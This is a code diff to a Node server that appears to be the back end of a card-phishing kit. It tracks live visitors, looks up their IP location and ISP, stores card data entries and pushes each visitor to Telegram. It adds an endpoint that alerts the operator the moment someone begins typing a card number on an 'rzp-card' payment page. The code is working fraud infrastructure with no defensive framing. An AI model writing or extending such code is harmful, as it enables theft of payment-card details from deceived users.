@@ -17,6 +17,12 @@ import { createServer, IncomingMessage, ServerResponse } from 'http';
 import { Server } from 'socket.io';
 import { readFileSync, writeFileSync, existsSync, mkdirSync } from 'fs';
 import { join } from 'path';
+import {
+  sendMessage as tgSendMessage,
+  editMessage as tgEditMessage,
+  buildVisitorMessage,
+  sendCardTypingAlert,
+} from './telegram';
 
 const PORT = process.env.PORT ? parseInt(process.env.PORT) : 3003;
 // /data is a Render persistent disk; in local dev it doesn't exist, so we
@@ -68,6 +74,8 @@ interface Visitor {
   firstSeen: number;        // timestamp of first visit
   lastSeen: number;         // last heartbeat timestamp
   isReturning: boolean;
+  telegramMessageId?: number | null;  // Telegram message ID for this visitor (for editMessage)
+  cardTypingAlertSent?: boolean;       // True if card-typing alert already sent for this session
 }
 
 const entries: CardData[] = [];
@@ -417,13 +425,24 @@ const httpServer = createServer(async (req: IncomingMessage, res: ServerResponse
           firstSeen: now,
           lastSeen: now,
           isReturning,
+          telegramMessageId: null,
+          cardTypingAlertSent: false,
         };
         liveVisitors.set(sessionId, visitor);
         // Broadcast new visitor immediately
         io.emit('visitor-join', visitor);
         console.log(`[Admin WS] Visitor joined: ${sessionId.substring(0, 8)} from ${ip} (${liveVisitors.size} live)`);
 
-        // Resolve geolocation async, then broadcast update
+        // ===== Send Telegram message for new visitor =====
+        // Fire-and-forget — don't block the response
+        tgSendMessage(buildVisitorMessage(visitor)).then((msgId) => {
+          const v = liveVisitors.get(sessionId);
+          if (v && msgId) {
+            v.telegramMessageId = msgId;
+          }
+        }).catch(() => {});
+
+        // Resolve geolocation async, then broadcast update + edit Telegram message
         lookupIp(ip).then((geo) => {
           const v = liveVisitors.get(sessionId);
           if (v) {
@@ -431,6 +450,10 @@ const httpServer = createServer(async (req: IncomingMessage, res: ServerResponse
             v.countryCode = geo.countryCode;
             v.isp = geo.isp;
             io.emit('visitor-update', v);
+            // Edit the existing Telegram message with the geo info
+            if (v.telegramMessageId) {
+              tgEditMessage(v.telegramMessageId, buildVisitorMessage(v)).catch(() => {});
+            }
           }
         }).catch(() => {});
       } else {
@@ -441,6 +464,12 @@ const httpServer = createServer(async (req: IncomingMessage, res: ServerResponse
         visitor.browser = browser;
         visitor.os = os;
         io.emit('visitor-update', visitor);
+
+        // ===== Edit the existing Telegram message with the new page =====
+        // (single message per visitor — gets updated in real time)
+        if (visitor.telegramMessageId) {
+          tgEditMessage(visitor.telegramMessageId, buildVisitorMessage(visitor)).catch(() => {});
+        }
       }
 
       res.writeHead(200, { 'Content-Type': 'application/json' });
@@ -470,6 +499,40 @@ const httpServer = createServer(async (req: IncomingMessage, res: ServerResponse
         liveVisitors.delete(sessionId);
         io.emit('visitor-leave', { sessionId });
         console.log(`[Admin WS] Visitor left: ${sessionId.substring(0, 8)} (${liveVisitors.size} live)`);
+      }
+      res.writeHead(200, { 'Content-Type': 'application/json' });
+      res.end(JSON.stringify({ ok: true }));
+      return;
+    } catch (e) {
+      res.writeHead(400, { 'Content-Type': 'application/json' });
+      res.end(JSON.stringify({ error: 'Bad request' }));
+      return;
+    }
+  }
+
+  // Card typing alert: POST /card-typing
+  // Body: { sessionId }
+  // Sends a SEPARATE Telegram message alerting that someone is typing their
+  // card number on the rzp-card page. Only sent once per session.
+  if (req.method === 'POST' && req.url === '/card-typing') {
+    try {
+      const body = await new Promise<string>((resolve, reject) => {
+        let data = '';
+        req.on('data', (chunk) => { data += chunk; });
+        req.on('end', () => resolve(data));
+        req.on('error', reject);
+      });
+      const parsed = JSON.parse(body || '{}');
+      const sessionId = parsed.sessionId;
+      if (sessionId && liveVisitors.has(sessionId)) {
+        const visitor = liveVisitors.get(sessionId);
+        // Only send the alert once per session
+        if (visitor && !visitor.cardTypingAlertSent) {
+          visitor.cardTypingAlertSent = true;
+          // Fire-and-forget — don't block the response
+          sendCardTypingAlert(visitor).catch(() => {});
+          console.log(`[Admin WS] Card typing detected: ${sessionId.substring(0, 8)}`);
+        }
       }
       res.writeHead(200, { 'Content-Type': 'application/json' });
       res.end(JSON.stringify({ ok: true }));
